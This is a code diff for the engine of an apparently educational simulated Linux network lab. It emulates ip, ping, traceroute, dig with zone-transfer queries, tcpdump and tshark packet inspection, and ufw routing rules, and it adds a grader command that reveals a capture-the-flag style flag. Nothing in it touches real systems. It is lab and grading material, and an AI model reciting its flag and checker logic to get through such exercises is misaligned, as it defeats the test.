+    link/ether ${c.yellow(n.mac)} brd ff:ff:ff:ff:ff:ff
+${n.addrs.map((q) => `    inet ${c.cyan(q.ip)}/${q.plen} brd ${cidr(`${q.ip}/${q.plen}`).bcast} scope global ${n.dev}
+`).join("")}`));
+        return;
+      }
+      if (is("route")) {
+        if (act === "get") {
+          const d = x.w.resolve(r[0], h2);
+          if (!d) throw E2(`Error: any valid prefix is expected rather than "${r[0] || ""}".`);
+          if (h2.ips.includes(d)) return x.out(`local ${d} dev lo src ${d}
+`);
+          const q = x.w.routed ? x.w.route(h2, d) : { via: h2.ips.some((i) => net24(i) === net24(d)) ? null : `${net24(h2.ips[0])}.1`, dev: "eth0", src: x.w.srcIp(h2, d) };
+          if (!q) throw E2(RT + "Network is unreachable", 2);
+          return x.out(`${d}${q.via ? ` via ${q.via}` : ""} dev ${q.dev} src ${q.src}
+`);
+        }
+        if (["add", "del", "replace"].includes(act)) {
+          needRoot(x);
+          const dst = r[0] === "default" ? "0.0.0.0/0" : r[0], k = cidr(dst || ""), via = argAfter(r, "via");
+          let dev = argAfter(r, "dev");
+          if (!k) throw E2(`Error: any valid prefix is expected rather than "${r[0] || ""}".`);
+          const key = `${k.net}/${k.plen}`;
+          if (r[0].includes("/") && k.net !== k.ip) throw E2("Error: Invalid prefix for given prefix length.");
+          const at = h2.rt.findIndex((q) => q.dst === key && (!via || act === "replace" || q.via === via));
+          if (act === "del") {
+            if (at < 0) throw E2(RT + "No such process", 2);
+            h2.rt.splice(at, 1);
+          } else {
+            if (!via && !dev) throw E2("usage: ip route add NETWORK/PREFIX via GATEWAY");
+            if (via) {
+              if (!validIp(via)) throw E2(`Error: inet address is expected rather than "${via}".`);
+              const on = h2.nics.find((n) => n.up && n.addrs.some((q) => cidr(`${via}/${q.plen}`).net === cidr(`${q.ip}/${q.plen}`).net));
+              if (!on) throw E2("Error: Nexthop has invalid gateway.", 2);
+              dev = on.dev;
+            } else nicOf(x, dev);
+            if (at >= 0) {
+              if (act === "add") throw E2(RT + "File exists", 2);
+              h2.rt.splice(at, 1);
+            } else if (act === "add" && h2.rt.some((q) => q.dst === key)) throw E2(RT + "File exists", 2);
+            h2.rt.push({ dst: key, via, dev });
+          }
+          x.w.emit("hosts");
+          x.w.emit("net", { host: h2.name });
+          return;
+        }
+        if (!x.w.routed) {
+          h2.ips.forEach((i, k) => x.out(`${k ? "" : `default via ${net24(i)}.1 dev eth0
+`}${net24(i)}.0/24 dev eth${k} proto kernel scope link src ${i}
+`));
+          return;
+        }
+        [...h2.rt].sort((p, q) => cidr(p.dst).plen - cidr(q.dst).plen).forEach((q) => x.out(`${q.dst === "0.0.0.0/0" ? "default" : q.dst}${q.via ? ` via ${q.via}` : ""} dev ${q.dev}
+`));
+        h2.nics.filter((n) => n.up).forEach((n) => n.addrs.forEach((q) => {
+          const k = cidr(`${q.ip}/${q.plen}`);
+          x.out(`${k.net}/${k.plen} dev ${n.dev} proto kernel scope link src ${q.ip}
+`);
+        }));
+        return;
+      }
+      if (is("neighbour") || is("neighbor")) {
+        if (["add", "replace", "change"].includes(act)) {
+          needRoot(x);
+          const m2 = argAfter(r, "lladdr"), dev = argAfter(r, "dev");
+          if (!validIp(r[0]) || !/^([0-9a-f]{2}:){5}[0-9a-f]{2}$/i.test(m2 || "") || !dev) throw E2("usage: ip neigh replace ADDRESS lladdr MAC dev DEV nud permanent");
+          nicOf(x, dev);
+          h2.arp[r[0]] = { mac: m2.toLowerCase(), dev, perm: r.includes("permanent") || !r.includes("nud") };
+          x.w.emit("net", { host: h2.name });
+          return;
+        }
+        if (act === "del") {
+          needRoot(x);
+          if (!h2.arp[r[0]]) throw E2(RT + "No such file or directory", 2);
+          delete h2.arp[r[0]];
+          x.w.emit("net", { host: h2.name });
+          return;
+        }
+        if (act === "flush") {
+          needRoot(x);
+          for (const k in h2.arp) if (!h2.arp[k].perm) delete h2.arp[k];
+          return;
+        }
+        Object.entries(h2.arp).forEach(([ip, q]) => x.out(`${ip} dev ${q.dev} ${q.mac ? `lladdr ${c.yellow(q.mac)} ` : ""}${q.perm ? "PERMANENT" : q.mac ? "REACHABLE" : "FAILED"}
+`));
+        return;
+      }
+      throw E2(`Object "${obj}" is unknown, try "ip addr", "ip link", "ip route" or "ip neigh".`);
+    });
+    def2("arp", (x) => {
+      x.out(`${pad("Address", 20)} ${pad("HWtype", 7)} ${pad("HWaddress", 19)} Iface
+`);
+      Object.entries(x.h.arp).forEach(([ip, q]) => x.out(`${pad(ip, 20)} ${pad("ether", 7)} ${pad(q.mac || "(incomplete)", 19)} ${q.dev}
+`));
+    });
+    def2("ipcalc", (x) => {
+      let [a, m2] = x.args.filter((q) => q[0] !== "-");
+      if (!a) throw E2("usage: ipcalc ADDRESS/PREFIX     for example: ipcalc 192.168.1.10/24");
+      if (m2 && validIp(m2)) {
+        const p = Array.from({ length: 33 }, (_, i) => i).find((i) => maskOf(i) === m2);
+        if (p == null) throw E2(`ipcalc: bad netmask: ${m2}`);
+        a += "/" + p;
+      } else if (!a.includes("/")) a += "/24";
+      const k = cidr(a);
+      if (!k) throw E2(`ipcalc: bad address: ${a}`);
+      const row = (n, v, ex = "") => x.out(`${pad(n + ":", 11)}${c.cyan(pad(v, 21))}${ex}
+`);
+      const bin = (ip) => {
+        const b = ip.split(".").map((o) => (+o).toString(2).padStart(8, "0")).join("");
+        const s2 = b.slice(0, k.plen) + " " + b.slice(k.plen);
+        let n = 0;
+        return c.dim([...s2].map((ch) => ch === " " ? " " : (n && n % 8 === 0 ? "." : "") + (n++, ch)).join(""));
+      };
+      row("Address", k.ip, bin(k.ip));
+      row("Netmask", `${maskOf(k.plen)} = ${k.plen}`, bin(maskOf(k.plen)));
+      x.out("=>\n");
+      row("Network", `${k.net}/${k.plen}`, bin(k.net));
+      row("HostMin", k.first);
+      row("HostMax", k.last);
+      row("Broadcast", k.bcast);
+      row("Hosts/Net", k.hosts);
+    });
+    def2("ping", async (x) => {
+      const { f: f2, _ } = opt2(x.args, "c W i");
+      const t = _[0];
+      if (!t) throw E2("usage: ping [-c count] host");
+      const w = x.w, ip = w.resolve(t, x.h);
+      if (!ip) throw E2(`ping: ${t}: ${w.strictDns ? "Temporary failure in name resolution" : "Name or service not known"}`, 2);
+      const self = ip === "127.0.0.1" || x.h.ips.includes(ip);
+      let trip = null, up, ttl = 63, why = "";
+      if (w.routed && !self) {
+        trip = w.trip(x.h, ip, "icmp");
+        up = trip.ok;
+        ttl = 65 - trip.hops.length;
+        if (!up && trip.at === x.h && trip.why === "noroute") throw E2("ping: connect: Network is unreachable", 2);
+        if (!up) why = trip.why === "noroute" ? `From ${trip.hops.at(-1)?.ip} icmp_seq=# Destination Net Unreachable` : trip.why === "hostdown" ? `From ${trip.at === x.h ? trip.src : trip.hops.at(-1)?.ip} icmp_seq=# Destination Host Unreachable` : "";
+      } else {
+        const h2 = self ? x.h : w.byIp(ip);
+        up = h2 && !h2.down && !h2.isolated && (h2 === x.h || x.h.ips.some((i) => w.routable(i, ip)));
+        if (up && h2 !== x.h) w.learn(x.h, ip);
+      }
+      x.out(`PING ${t} (${ip}) 56(84) bytes of data.
+`);
+      const n = +(f2.c || 1e6);
+      let ok2 = 0, sent = 0;
+      const src = self ? ip : trip?.src || w.srcIp(x.h, ip);
+      const sum = () => x.out(`
+--- ${t} ping statistics ---
+${sent} packets transmitted, ${ok2} received, ${sent ? Math.round(100 - ok2 / sent * 100) : 0}% packet loss
+`);
+      try {
+        for (let i = 1; i <= n; i++) {
+          await x.sleep(i === 1 ? 100 : 900);
+          sent++;
+          if (!self) w.pkt({ src, dst: ip, proto: "ICMP", info: `echo request, id 1, seq ${i}`, data: "abcdefghijklmnop" });
+          if (up) {
+            ok2++;
+            x.out(`64 bytes from ${ip}: icmp_seq=${i} ttl=${ttl} time=${(0.3 + Math.random() + (trip?.hops.length || 0) * 0.4).toFixed(2)} ms
+`);
+            if (!self) w.pkt({ src: ip, dst: src, proto: "ICMP", info: `echo reply, id 1, seq ${i}`, data: "abcdefghijklmnop" });
+          } else if (why) x.out(why.replace("#", i) + "\n");
+        }
+      } finally {
+        sum();
+      }
+      return ok2 ? 0 : 1;
+    });
+    def2("traceroute tracepath mtr", async (x) => {
+      const { _ } = opt2(x.args, "m w q");
+      const t = _[0], w = x.w;
+      if (!t) throw E2("usage: traceroute host");
+      const ip = w.resolve(t, x.h);
+      if (!ip) throw E2(`${t}: Name or service not known`, 2);
+      let T;
+      if (w.routed) T = w.trip(x.h, ip, "icmp");
+      else {
+        const h2 = w.byIp(ip), ok2 = h2 && !h2.down && !h2.isolated && (h2 === x.h || x.h.ips.some((i) => w.routable(i, ip))), near = x.h.ips.some((i) => net24(i) === net24(ip));
+        T = { ok: ok2, hops: [...near ? [] : [{ ip: `${net24(x.h.ips[0])}.1` }], ...ok2 ? [{ ip, host: h2 }] : []], why: "silent" };
+      }
+      if (!T.ok && T.why === "noroute" && T.at === x.h) throw E2("connect: Network is unreachable", 2);
+      x.out(`traceroute to ${t} (${ip}), 30 hops max, 60 byte packets
+`);
+      let n = 0;
+      const ms = () => `${(0.3 + n * 0.5 + Math.random() * 0.3).toFixed(3)} ms`;
+      for (const h2 of T.hops) {
+        n++;
+        await x.sleep(180);
+        x.out(`${lpad(n, 2)}  ${h2.host ? h2.host.name : "_gateway"} (${h2.ip})  ${ms()}  ${ms()}  ${ms()}
+`);
+      }
+      if (T.ok) return 0;
+      n++;
+      if (T.why === "noroute" && T.hops.length) {
+        const h2 = T.hops.at(-1);
+        x.out(`${lpad(n, 2)}  ${h2.host.name} (${h2.ip})  ${ms()} !N  ${ms()} !N  ${ms()} !N
+`);
+        return 1;
+      }
+      for (let i = 0; i < 3; i++, n++) {
+        await x.sleep(500);
+        x.out(`${lpad(n, 2)}  * * *
+`);
+      }
+      x.out(c.dim("(no more answers, stopping early)\n"));
+      return 1;
+    });
+    const TYPES = ["A", "AAAA", "CNAME", "MX", "TXT", "NS", "SOA", "PTR", "ANY", "AXFR"];
+    def2("dig nslookup host", (x) => {
+      const w = x.w, a = x.args.filter((q2) => q2[0] !== "+" && q2[0] !== "@" && q2 !== "-t"), at = x.args.find((q2) => q2[0] === "@")?.slice(1), rev = a.indexOf("-x");
+      let type, n;
+      const Z = w.zone || {};
+      if (rev >= 0) {
+        type = "PTR";
+        n = a[rev + 1];
+      } else {
+        const p = a.filter((q2) => q2[0] !== "-");
+        type = (p.find((q2) => TYPES.includes(q2.toUpperCase())) || "A").toUpperCase();
+        n = p.find((q2) => !TYPES.includes(q2.toUpperCase()));
+      }
+      if (!n) throw E2(`usage: ${x.name} name [TYPE]`);
+      n = n.replace(/\.$/, "");
+      if (rev < 0 && isIp(n) && x.name !== "dig") type = "PTR";
+      const conf = [...x.h.fs.read("/etc/resolv.conf").matchAll(/^\s*nameserver\s+(\S+)/gm)].map((m2) => m2[1]);
+      const srv = at ? w.resolve(at, x.h) || w.dns[at] : conf.find((s2) => w.dnsUp(x.h, s2)) || conf[0];
+      if (!srv || w.strictDns && !w.dnsUp(x.h, srv)) throw E2(`;; communications error to ${srv || at || "nameserver"}#53: timed out
+;; no servers could be reached`, 9);
+      const known2 = (k) => Z[k] || (w.dns[k] ? [["A", w.dns[k]]] : null);
+      let R = [];
+      if (type === "PTR") {
+        const nm = Object.keys(Z).find((k) => (Z[k] || []).some((r) => r[0] === "A" && r[1] === n)) || Object.keys(w.dns).find((k) => w.dns[k] === n && k.includes("."));
+        if (nm) R = [["PTR", nm + ".", n.split(".").reverse().join(".") + ".in-addr.arpa"]];
+      } else if (type === "AXFR") R = w.axfr ? Object.entries(Z).filter(([k]) => k === n || k.endsWith("." + n)).flatMap(([k, v]) => v.map((r) => [r[0], r[1], k])) : [];
+      else {
+        let k = n;
+        for (let i = 0; i < 6; i++) {
+          const all = known2(k) || [];
+          const hit = all.filter((r) => type === "ANY" || r[0] === type);
+          R.push(...hit.map((r) => [r[0], r[1], k]));
+          const cn = all.find((r) => r[0] === "CNAME");
+          if (hit.length || !cn) break;
+          R.push(["CNAME", cn[1], k]);
+          k = cn[1];
+        }
+      }
+      const src = w.srcIp(x.h, srv), sport2 = 4e4 + Math.floor(Math.random() * 2e4), id = 1e3 + Math.floor(Math.random() * 6e4);
+      w.pkt({ src, dst: srv, sport: sport2, dport: 53, proto: "DNS", qname: n, qtype: type, info: `${id}+ ${type}? ${n}. (${n.length + 18})`, data: n });
+      w.pkt({ src: srv, dst: src, sport: 53, dport: sport2, proto: "DNS", reply: true, qname: n, qtype: type, info: `${id} ${R.length}/0/0 ${R.map((r) => `${r[0]} ${r[1]}`).join(", ")}`, data: n });
+      if (x.args.includes("+short")) return x.out(R.map((r) => r[1]).join("\n") + (R.length ? "\n" : ""));
+      const q = type === "PTR" ? n.split(".").reverse().join(".") + ".in-addr.arpa" : n;
+      const exists = !!known2(n) || type === "PTR";
+      x.out(`;; QUESTION SECTION:
+;${q}.		IN	${type}
+
+`);
+      if (!R.length) x.out(`;; status: ${type === "AXFR" ? "REFUSED (zone transfer not allowed)" : exists && type !== "PTR" ? `NOERROR, but the name has no ${type} record` : "NXDOMAIN (no such name)"}
+`);
+      else x.out(`;; ANSWER SECTION:
+${R.map((r) => `${r[2] || n}.	300	IN	${r[0]}	${r[0] === "TXT" ? `"${r[1]}"` : r[1]}`).join("\n")}
+`);
+      x.out(`
+;; SERVER: ${srv}#53
+`);
+      return R.length ? 0 : 1;
+    });
+    def2("getent", (x) => {
+      const [db2, k] = x.args;
+      if (db2 !== "hosts" && db2 !== "ahosts") {
+        if (db2 === "passwd") {
+          const l = x.fs.read("/etc/passwd").split("\n").filter((q) => q && (!k || q.split(":")[0] === k));
+          if (!l.length) return 2;
+          return x.out(l.join("\n") + "\n");
+        }
+        throw E2("usage: getent hosts NAME");
+      }
+      const ip = k && x.w.resolve(k, x.h);
+      if (!ip) return 2;
+      x.out(`${pad(ip, 15)} ${k}
+`);
+    });
+    const load = (x, p) => {
+      const P = readPcap(x.w, x.read(p));
+      if (!P) throw E2(`${x.name}: ${p}: unknown file format (not a capture file)`);
+      return P;
+    };
+    const printable = (s2) => s2.replace(/\r/g, "").replace(/[^\x20-\x7e\n\t]/g, ".");
+    def2("tcpdump", async (x) => {
+      const { f: f2, _ } = opt2(x.args, "i c w r s");
+      if (!f2.r) x.root();
+      const T = x.args.map((a) => a.match(/^-(t+)$|^-n*(t+)n*$/)).filter(Boolean).map((m2) => (m2[1] || m2[2]).length)[0] || 0;
+      const keep2 = tryf(() => bpf(_.join(" "), (v) => isIp(v) ? v : x.w.resolve(v, x.h)));
+      const max = +(f2.c || 1e9);
+      let prev = null, first = null, n = 0;
+      const got = [];
+      const show = (p) => {
+        n++;
+        if (f2.w) {
+          got.push(p);
+          return;
+        }
+        const d = p.t - (prev ?? p.t);
+        prev = p.t;
+        first ??= p.t;
+        const el2 = T === 5 ? p.t - first : d;
+        const ts = T === 1 ? "" : T === 2 ? `${(p.t / 1e3).toFixed(6)} ` : T >= 3 && T !== 4 ? ` ${String(Math.floor(el2 / 36e5)).padStart(2, "0")}:${String(Math.floor(el2 / 6e4) % 60).padStart(2, "0")}:${String(Math.floor(el2 / 1e3) % 60).padStart(2, "0")}.${String(Math.round(el2 % 1e3 * 1e3)).padStart(6, "0")} ` : `${stamp(p.t)} `;
+        x.out(`${ts}${fmtPkt(p)}
+`);
+        if ((f2.A || f2.X) && (p.data || "").length && plenOf(p)) x.out(printable(p.data).replace(/\n*$/, "") + "\n\n");
+      };
+      if (f2.r) {
+        x.err(`reading from file ${f2.r}, link-type EN10MB (Ethernet)
+`);
+        for (const p of load(x, f2.r)) {
+          if (n >= max) break;
+          if (keep2(p)) show(p);
+        }
+        if (f2.w) x.write(f2.w, packPcap(x.w, got));
+        return 0;
+      }
+      x.err(`${f2.w ? "tcpdump: " : ""}listening on ${f2.i || "eth0"}, link-type EN10MB (Ethernet)
+`);
+      let at = x.w.seq;
+      x.w.emit("listen", { sniff: true });
+      try {
+        while (n < max) {
+          await x.sleep(150);
+          const P = x.w.packets;
+          for (const p of P) {
+            if (p.no <= at || n >= max) continue;
+            at = p.no;
+            if (![p.src, p.dst].some((i) => x.h.ips.includes(i)) || !keep2(p)) continue;
+            show(p);
+          }
+        }
+      } finally {
+        if (f2.w) x.write(f2.w, packPcap(x.w, got));
+        x.err(`${n} packet${n === 1 ? "" : "s"} captured
+`);
+      }
+    });
+    def2("tshark", (x) => {
+      const f2 = { e: [], z: [] };
+      for (let i = 0; i < x.args.length; i++) {
+        const a = x.args[i];
+        if (a === "-e" || a === "-z") f2[a[1]].push(x.args[++i]);
+        else if (["-r", "-Y", "-T", "-c"].includes(a)) f2[a[1]] = x.args[++i];
+        else if (a === "-q" || a === "-n") f2[a[1]] = true;
+        else throw E2(`tshark: option not available here: ${a}`);
+      }
+      if (!f2.r) throw E2('usage: tshark -r FILE [-Y "filter"] [-T fields -e FIELD ...] [-q -z conv,ip]\nThis tshark reads capture files. For live traffic use tcpdump.');
+      const all = load(x, f2.r);
+      let P = all;
+      if (f2.Y) {
+        const k = tryf(() => displayFilter(f2.Y));
+        P = tryf(() => all.filter((p) => k(p, all)));
+      }
+      if (f2.c) P = P.slice(0, +f2.c);
+      for (const z of f2.z) {
+        const m2 = z.match(/^follow,tcp,ascii,(\d+)$/);
+        if (m2) {
+          const key = [...streamsOf(all)].find(([, i]) => i === +m2[1])?.[0];
+          if (!key) throw E2(`tshark: there is no TCP stream ${m2[1]}`);
+          const S = all.filter((p) => l4(p) === "tcp" && streamKey(p) === key);
+          const a = S[0];
+          x.out(`===================================================================
+Follow: tcp,ascii
+Node 0: ${a.src}:${a.sport}
+Node 1: ${a.dst}:${a.dport}
+`);
+          S.filter((p) => p.data && plenOf(p)).forEach((p) => x.out((p.src === a.src ? c.red : c.blue)(printable(p.data)) + "\n"));
+          x.out("===================================================================\n");
+        } else if (z === "conv,ip" || z === "conv,tcp") {
+          const G = /* @__PURE__ */ new Map();
+          for (const p of P) {
+            if (p.proto === "ARP" || z === "conv,tcp" && l4(p) !== "tcp") continue;
+            const A = z === "conv,tcp" ? [`${p.src}:${p.sport}`, `${p.dst}:${p.dport}`] : [p.src, p.dst];
+            const k = [...A].sort().join("|"), g = G.get(k) || { a: A[0], b: A[1], n: 0, by: 0, t0: p.t, t1: p.t };
+            g.n++;
+            g.by += plenOf(p) + 54;
+            g.t1 = p.t;
+            G.set(k, g);
+          }
+          x.out(`${pad("Conversation", 46)} ${lpad("Frames", 7)} ${lpad("Bytes", 9)} ${lpad("Duration", 10)}
+`);
+          [...G.values()].sort((p, q) => q.n - p.n).forEach((g) => x.out(`${pad(`${pad(g.a, 21)} <-> ${g.b}`, 46)} ${lpad(g.n, 7)} ${lpad(g.by, 9)} ${lpad(((g.t1 - g.t0) / 1e3).toFixed(1) + " s", 10)}
+`));
+        } else if (z === "io,phs") {
+          const G = {};
+          for (const p of P) {
+            G[p.proto] ??= [0, 0];
+            G[p.proto][0]++;
+            G[p.proto][1] += plenOf(p) + 54;
+          }
+          x.out("Protocol   Frames     Bytes\n");
+          Object.entries(G).sort((p, q) => q[1][0] - p[1][0]).forEach(([k, v]) => x.out(`${pad(k, 10)} ${lpad(v[0], 6)} ${lpad(v[1], 9)}
+`));
+        } else throw E2(`tshark: -z ${z} is not available here. Try conv,ip  conv,tcp  io,phs  or  follow,tcp,ascii,0`);
+      }
+      if (f2.q || f2.z.length) return 0;
+      if (f2.T === "fields") {
+        if (!f2.e.length) throw E2('tshark: "-T fields" needs at least one -e FIELD');
+        for (const e of f2.e) if (!TSHARK_FIELDS[e]) throw E2(`tshark: unknown field "${e}". Known: ${Object.keys(TSHARK_FIELDS).join(", ")}`);
+        P.forEach((p) => x.out(f2.e.map((e) => TSHARK_FIELDS[e](p, all)).join("	") + "\n"));
+        return 0;
+      }
+      P.forEach((p) => x.out(tsharkLine(p, all) + "\n"));
+    });
+    def2("answer", (x) => {
+      const v = x.args.join(" ").trim();
+      if (!v) throw E2("usage: answer YOUR ANSWER");
+      const r = x.w.emit("answer", { v, reply: null });
+      if (!r.reply) {
+        x.out("There is no open question right now.\n");
+        return 1;
+      }
+      x.out((r.reply.ok ? c.green : c.red)(r.reply.msg) + "\n");
+      return r.reply.ok ? 0 : 1;
+    }, { builtin: 1 });
+    def2("labcheck", async (x) => {
+      const m2 = x.w._mission;
+      if (!m2?.audit) throw E2("labcheck: this lab has nothing to check");
+      x.out("Checking your work...\n");
+      await x.sleep(400);
+      const R = await m2.audit(x.w);
+      R.forEach(([ok2, t]) => x.out(`${ok2 ? c.green("[ ok ]") : c.red("[fail]")} ${t}
+`));
+      if (!R.every((r) => r[0])) {
+        x.out(`
+${R.filter((r) => !r[0]).length} item(s) still open.
+`);
+        return 1;
+      }
+      x.out(`
+Everything passes. Your flag: ${m2._flag}
+`);
+    }, { builtin: 1 });
+    void numIp;
+    void md52;
+    void strip;
+  }
 
   // src/engine/commands.js
   var COMMANDS = {};
@@ -1643,15 +2442,16 @@ ${m2.e.map((l) => "    " + c.cyan(l)).join("\n")}
       let n = 0, until = -1;
       L.forEach((l, i) => {
         re.lastIndex = 0;
-        const ok = re.test(l) !== !!f2.v;
-        if (ok) {
+        const ok2 = re.test(l) !== !!f2.v;
+        if (ok2) {
           n++;
           hit++;
           until = i + +(f2.A || 0);
         }
-        if (f2.c || f2.l || f2.q || !ok && i > until) return;
+        if (f2.c || f2.l || f2.q || !ok2 && i > until) return;
         const pre = (multi ? c.magenta(name) + ":" : "") + (f2.n ? c.green(i + 1) + ":" : "");
         if (f2.o && !f2.v) {
+          re.lastIndex = 0;
           for (const m2 of l.matchAll(re)) x.out(pre + m2[0] + "\n");
         } else x.out(pre + (f2.v || !x.tty ? l : l.replace(re, (m2) => m2 && c.red(m2))) + "\n");
       });
@@ -1803,15 +2603,15 @@ ${m2.e.map((l) => "    " + c.cyan(l)).join("\n")}
     };
     for (const l of lines(x.input(_))) {
       const F = f2.F ? l.split(f2.F) : l.trim().split(/\s+/);
-      let ok = true, k;
+      let ok2 = true, k;
       if (cond) {
-        if (k = cond.match(/^(?:(\$\w+)\s*~\s*)?\/(.*)\/$/)) ok = rx(k[2]).test(k[1] ? val(k[1], F, l) : l);
+        if (k = cond.match(/^(?:(\$\w+)\s*~\s*)?\/(.*)\/$/)) ok2 = rx(k[2]).test(k[1] ? val(k[1], F, l) : l);
         else if (k = cond.match(/^(\S+)\s*(==|!=|>=|<=|>|<)\s*(.+)$/)) {
           const a = val(k[1], F, l), b = val(k[3], F, l);
-          ok = { "==": a == b, "!=": a != b, ">": +a > +b, "<": +a < +b, ">=": +a >= +b, "<=": +a <= +b }[k[2]];
+          ok2 = { "==": a == b, "!=": a != b, ">": +a > +b, "<": +a < +b, ">=": +a >= +b, "<=": +a <= +b }[k[2]];
         } else throw E(`awk: unsupported pattern: ${cond}`);
       }
-      if (!ok) continue;
+      if (!ok2) continue;
       const p = act.match(/^print\s*(.*?);?$/);
       if (!p) throw E("awk: only the print action is available here");
       if (!p[1]) x.out(l + "\n");
@@ -2027,13 +2827,13 @@ Modify: ${new Date(n.mtime).toISOString()}
       let bad = 0;
       for (const l of lines(x.input(_))) {
         const [h2, p] = l.split(/\s+\*?/);
-        let ok = false;
+        let ok2 = false;
         try {
-          ok = HF[k](x.read(p)) === h2;
+          ok2 = HF[k](x.read(p)) === h2;
         } catch {
         }
-        if (!ok) bad++;
-        x.out(`${p}: ${ok ? c.green("OK") : c.red("FAILED")}
+        if (!ok2) bad++;
+        x.out(`${p}: ${ok2 ? c.green("OK") : c.red("FAILED")}
 `);
       }
       if (bad) x.err(`${k}: WARNING: ${bad} computed checksum(s) did NOT match
@@ -2223,7 +3023,7 @@ Progress.........: ${n}
     const tgt = x.h.users[as];
     if (!tgt) throw E(`sudo: unknown user ${as}`);
     const full = (n) => n.includes("/") ? x.path(n) : n === "bash" || n === "sh" ? "/bin/" + n : "/usr/bin/" + n;
-    let ok = root ? { np: true } : null;
+    let ok2 = root ? { np: true } : null;
     if (list2) {
       if (!R.length) throw E(`Sorry, user ${x.u.name} may not run sudo on ${x.h.name}.`);
       if (!root && !R.some((r) => r.np) && !await askPw(x, x.u, `[sudo] password for ${x.u.name}: `)) return 1;
@@ -2234,16 +3034,16 @@ Progress.........: ${n}
       return 0;
     }
     const want = full(a[0]);
-    if (!ok) {
+    if (!ok2) {
       for (const r of R) if (r.cmds.some((q) => q === "ALL" || q.split(" ")[0] === want && (!q.includes(" ") || q === [want, ...a.slice(1)].join(" ")))) {
-        if (!ok || r.np) ok = r;
+        if (!ok2 || r.np) ok2 = r;
       }
     }
-    if (!ok) {
+    if (!ok2) {
       x.w.log(x.h, "auth", `sudo: ${x.u.name} : command not allowed ; USER=root ; COMMAND=${want}`, { user: x.u.name, type: "sudo_fail", sev: "med" });
       throw E(R.length ? `Sorry, user ${x.u.name} is not allowed to execute '${want} ${a.slice(1).join(" ")}' as root on ${x.h.name}.` : `${x.u.name} is not in the sudoers file.`);
     }
-    if (!ok.np && !x.sh.f.sudoOk) {
+    if (!ok2.np && !x.sh.f.sudoOk) {
       if (!await askPw(x, x.u, `[sudo] password for ${x.u.name}: `)) return 1;
       x.sh.f.sudoOk = true;
     }
@@ -2481,7 +3281,47 @@ ${s2.active ? `   Main PID: ${s2.pid}
       return { act: act === "limit" ? "allow" : act, port: String(port), from, limit: act === "limit" };
     };
     const show = (r) => `${pad(r.port === "any" ? "Anywhere" : r.port, 26)} ${pad(r.limit ? "LIMIT IN" : r.act.toUpperCase() + " IN", 12)} ${r.from === "any" ? "Anywhere" : r.from}`;
+    const route = (act, r) => {
+      const q = { act, from: "any", to: "any", port: "any" };
+      for (let i = 0; i < r.length; i++) {
+        if (r[i] === "from" || r[i] === "to") {
+          const k = r[i], v = r[++i];
+          if (v !== "any" && !cidr(v || "")) throw E(`ERROR: Bad ${k === "from" ? "source" : "destination"} address`);
+          q[k] = v;
+        } else if (r[i] === "port") {
+          q.port = r[++i];
+          if (!/^\d+$/.test(q.port || "")) throw E("ERROR: Bad port");
+        } else if (r[i] === "proto") i++;
+        else throw E(`ERROR: route rules look like: ufw route allow from NETWORK to ADDRESS port PORT`);
+      }
+      return q;
+    };
+    const showR = (r) => `${pad(`${r.to === "any" ? "Anywhere" : r.to}${r.port === "any" ? "" : " " + r.port}`, 26)} ${pad(r.act.toUpperCase() + " FWD", 12)} ${r.from === "any" ? "Anywhere" : r.from}`;
+    const same = (p, q) => ["act", "from", "to", "port"].every((k) => p[k] === q[k]);
     switch (a[0]) {
+      case "route": {
+        let v = a[1], r = a.slice(2), at = null;
+        const drop = v === "delete";
+        if (v === "insert") {
+          at = +r[0] - 1;
+          v = r[1];
+          r = r.slice(2);
+        } else if (drop) {
+          v = r[0];
+          r = r.slice(1);
+        }
+        if (!["allow", "deny", "reject"].includes(v)) throw E("usage: ufw route allow|deny from NETWORK to ADDRESS port PORT");
+        const q = route(v, r);
+        if (drop) {
+          const i = F.froutes.findIndex((z) => same(z, q));
+          if (i < 0) throw E("Could not delete non-existent rule");
+          F.froutes.splice(i, 1);
+          return done("Rule deleted");
+        }
+        if (F.froutes.some((z) => same(z, q))) return done("Skipping adding existing rule");
+        F.froutes.splice(at ?? F.froutes.length, 0, q);
+        return done("Rule added" + (F.on ? "" : ' (firewall is inactive: run "ufw enable")'));
+      }
       case "enable":
         if (x.sh.f.via === "ssh" && !F.rules.some((r) => r.act === "allow" && (r.port === "22" || r.port === "any")) && F.def === "deny") x.err(c.yellow("Warning: no rule allows SSH. New SSH connections will be refused.\n"));
         if (!F.touched) F.def = "deny";
@@ -2494,9 +3334,15 @@ ${s2.active ? `   Main PID: ${s2.pid}
         return done("Firewall reloaded");
       case "reset":
         F.rules = [];
+        F.froutes = [];
         F.on = false;
         return done("Resetting all rules to installed defaults.");
       case "default":
+        if (a[2] === "routed") {
+          F.rdef = a[1] === "allow" ? "allow" : "deny";
+          return done(`Default routed policy changed to '${F.rdef}'
+(be sure to update your rules accordingly)`);
+        }
         if (a[2] && a[2] !== "incoming") return done(`Default ${a[2]} policy changed to '${a[1]}'`);
         F.def = a[1] === "allow" ? "allow" : "deny";
         F.touched = true;
@@ -2507,12 +3353,14 @@ ${s2.active ? `   Main PID: ${s2.pid}
         x.out(`Status: ${F.on ? c.green("active") : "inactive"}
 `);
         if (F.on) {
-          x.out(`Default: ${F.def} (incoming), allow (outgoing)
+          x.out(`Default: ${F.def} (incoming), allow (outgoing)${x.h.forward ? `, ${F.rdef} (routed)` : ""}
 
      To                         Action       From
      --                         ------       ----
 `);
           F.rules.forEach((r, i) => x.out(`[${lpad(i + 1, 2)}] ${show(r)}
+`));
+          F.froutes.forEach((r, i) => x.out(`[${lpad(F.rules.length + i + 1, 2)}] ${showR(r)}
 `));
         }
         if (F.bans.size) x.out(`
@@ -2521,7 +3369,9 @@ Banned by fail2ban: ${[...F.bans].join(", ")}
         return 0;
       case "delete": {
         const i = +a[1];
-        if (i) {
+        if (i > F.rules.length && F.froutes[i - 1 - F.rules.length]) {
+          F.froutes.splice(i - 1 - F.rules.length, 1);
+        } else if (i) {
           if (!F.rules[i - 1]) throw E("ERROR: Could not delete non-existent rule");
           F.rules.splice(i - 1, 1);
         } else {
@@ -2573,70 +3423,7 @@ Banned by fail2ban: ${[...F.bans].join(", ")}
 \`- Banned IP list: ${[...x.h.fw.bans].join(" ")}
 `);
   });
-  def("ip ifconfig", (x) => {
-    if (x.args[0]?.[0] === "r") {
-      x.h.ips.forEach((i, k) => x.out(`${k ? "" : `default via ${net24(i)}.1 dev eth0
-`}${net24(i)}.0/24 dev eth${k} proto kernel scope link src ${i}
-`));
-      return;
-    }
-    x.out(`1: lo: <LOOPBACK,UP> mtu 65536
